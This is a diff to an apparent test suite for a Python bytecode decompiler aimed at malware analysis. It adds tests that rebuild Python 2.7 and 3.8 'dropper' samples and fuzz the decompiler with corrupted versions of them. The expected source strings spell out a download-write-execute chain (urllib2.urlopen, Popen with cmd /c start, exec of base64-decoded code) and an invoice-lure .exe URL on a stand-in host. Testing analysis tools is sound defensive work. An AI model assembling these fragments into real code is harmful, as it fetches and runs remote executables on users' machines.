@@ -56,6 +56,25 @@ def test_foreign_version_sample_rebuilt() -> None:
     assert "http://cdn-update.example.net/invoice/factura-2026-0187.exe" in r["strings"]
 
 
+def test_python27_sample_rebuilt() -> None:
+    r = d.decompile(_ms().pyc27_dropper())
+    assert r["version"] == "2.7" and not r["error"]
+    src = r["source"]
+    for want in ("import urllib2", "data = urllib2.urlopen(URL, timeout=10).read()",
+                 "with open(path, 'wb') as f:", "class Loader(object):", "def run(self, p):",
+                 "Popen(['cmd', '/c', 'start', p], stdout=PIPE, shell=True)", "for i in range(3):",
+                 "exec base64.b64decode('cHJpbnQgJ0ZhY3R1cmEgMjAyNi0wMTg3Jw==')",
+                 "print ('done %r %d' % (p, len(p)))"):
+        assert want in src, want
+    assert "http://cdn-update.example.net/invoice/factura-2026-0187.exe" in r["strings"]
+
+
+def test_header_sizes_and_magic() -> None:
+    assert d.version_for_magic(62211) == "2.7" and d.version_for_magic(3379) == "3.6"
+    assert d.version_for_magic(3394) == "3.7" and d.version_for_magic(3310) is None    # 3.4: not covered
+    assert (d.header_size("2.7"), d.header_size("3.6"), d.header_size("3.7")) == (8, 12, 16)
+
+
 def test_current_interpreter_matches_marshal(tmp_path: Path) -> None:
     blob = _pyc(tmp_path)
     co, ver = d.load_pyc(blob)
@@ -88,12 +107,12 @@ def test_pycdc_comparison(tmp_path: Path, monkeypatch) -> None:
 
 
 def test_hostile_bytes_never_raise() -> None:
-    blob = _ms().pyc38_dropper()
     rnd = random.Random(187)
-    for _ in range(500):
-        b = bytearray(blob)
-        for _ in range(rnd.randint(1, 8)):
-            b[rnd.randrange(16, len(b))] = rnd.randrange(256)
-        d.decompile(bytes(b))
+    for blob in (_ms().pyc38_dropper(), _ms().pyc27_dropper()):
+        for _ in range(500):
+            b = bytearray(blob)
+            for _ in range(rnd.randint(1, 8)):
+                b[rnd.randrange(8, len(b))] = rnd.randrange(256)
+            d.decompile(bytes(b))
     assert d.decompile(b"\x00" * 40)["error"]
     assert d.version_for_magic(3413) == "3.8" and d.version_for_magic(3571) == "3.13"
